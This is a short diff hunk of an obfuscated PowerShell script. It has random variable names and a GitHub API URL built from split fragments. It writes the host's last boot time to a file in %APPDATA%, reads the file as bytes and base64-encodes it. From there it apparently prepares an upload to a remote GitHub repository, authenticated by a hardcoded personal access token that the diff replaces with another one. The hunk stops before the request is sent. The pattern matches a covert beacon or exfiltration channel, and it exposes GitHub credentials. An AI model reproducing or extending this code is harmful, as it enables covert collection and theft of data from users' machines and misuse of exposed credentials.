@@ -4,7 +4,7 @@ $ffffjhejkhrtu3 = "$hgfjhgsaf-$cyhwjehbf-XXX-kkk.txt"
 $ssdjsvuewrjhtb = Join-Path $env:appdata $ffffjhejkhrtu3
 (Get-CimInstance Win32_OperatingSystem).LastBootUpTime | Out-File -FilePath $ssdjsvuewrjhtb
 $aaahgy218sfdh = "htt"+"ps"+":/"+"/a" + "pi.g" + "ith" + "ub.com/re" + "pos/nightcrowpart1-wq/testRepot/contents/test1/" + $ffffjhejkhrtu3
-$gggwhjkjrh = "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"
+$gggwhjkjrh = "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"
 $ffhuiwe9f7sd = Get-Content -Path $ssdjsvuewrjhtb -Encoding Byte
 $ffghy672jhdwe = [Convert]::ToBase64String($ffhuiwe9f7sd)
 $bbbhjdkhje = @{
